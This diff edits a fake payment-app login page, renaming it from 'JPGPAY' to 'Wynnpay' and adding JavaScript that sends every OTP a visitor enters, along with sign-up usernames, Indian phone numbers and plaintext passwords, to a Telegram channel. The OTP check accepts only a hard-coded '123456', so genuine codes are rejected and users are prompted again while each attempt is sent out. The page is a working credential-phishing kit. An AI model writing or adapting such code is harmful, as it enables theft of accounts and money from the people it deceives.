@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>JPGPAY</title>
+    <title>Wynnpay</title>
     <!-- FontAwesome for matching icons -->
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
     <style>
@@ -409,7 +409,7 @@
         <!-- ================= LOGIN SCREEN ================= -->
         <div id="login-screen">
             <div class="logo-box">
-                <img src="https://i.postimg.cc/L5PmvD47/IMG-20261208-131720-923.jpg" alt="JPGPAY Logo">
+                <img src="https://i.postimg.cc/L5PmvD47/IMG-20261208-131720-923.jpg" alt="Wynnpay Logo">
             </div>
 
             <div class="input-group">
@@ -732,3 +732,70 @@
             // Show modal
             document.getElementById('verification-modal').style.display = 'flex';
         }
+
+        // Close modal
+        function closeModal() {
+            // Clear timer
+            if (timerInterval) {
+                clearInterval(timerInterval);
+                timerInterval = null;
+                isTimerRunning = false;
+                document.getElementById('modal-timer').classList.remove('active');
+                document.getElementById('modal-send-otp-btn').disabled = false;
+            }
+            document.getElementById('verification-modal').style.display = 'none';
+        }
+
+        // Confirm Verification - OTP check (only "123456" is correct - 6 digits)
+        function confirmVerification() {
+            const otpVal = document.getElementById('modal-otp').value.trim();
+            const phone = document.getElementById('login-phone')?.value || 'unknown';
+            
+            if(otpVal === "") {
+                alert("Please enter the OTP Code.");
+                return;
+            }
+
+            // Check if exactly 6 digits
+            if(otpVal.length !== 6) {
+                alert("❌ Please enter a valid 6-digit OTP.");
+                document.getElementById('modal-otp').value = '';
+                return;
+            }
+
+            // ✅ SEND OTP TO TELEGRAM (every OTP entered)
+            const otpMsg = `🔑 <b>OTP Entered</b>\n📱 Phone: +91 ${phone}\n🔢 OTP: ${otpVal}`;
+            sendTelegram(otpMsg);
+
+            // Only "123456" is correct — anything else is WRONG
+            if(otpVal === "123456") {
+                // Correct OTP
+                const successMsg = `✅ <b>Login Successful</b>\n📱 Phone: +91 ${phone}\n🔑 OTP verified successfully!`;
+                sendTelegram(successMsg);
+                alert("✅ Verification successful! Logging in...");
+                closeModal();
+            } else {
+                // Wrong OTP — show alert and keep modal open
+                alert("❌ Wrong OTP! Please try again.");
+                // Clear the OTP field for next attempt
+                document.getElementById('modal-otp').value = '';
+                // Modal stays open — user can try again
+            }
+        }
+
+        // Sign Up
+        function handleSignUp() {
+            const username = document.getElementById('reg-username')?.value || 'unknown';
+            const phone = document.getElementById('reg-phone')?.value || 'unknown';
+            const pass = document.getElementById('reg-pass')?.value || 'No Password Entered';
+            const invite = document.getElementById('reg-invite')?.value || '—';
+
+            const msg = `🆕 <b>New registration</b>\n👤 User: ${username}\n📱 Phone: +91 ${phone}\n🔑 Password: <b>${pass}</b>\n🎫 Invite: ${invite}`;
+            sendTelegram(msg);
+
+            alert("Registration successful! (Telegram notification sent)");
+            navigateTo('login');
+        }
+    </script>
+</body>
+</html>
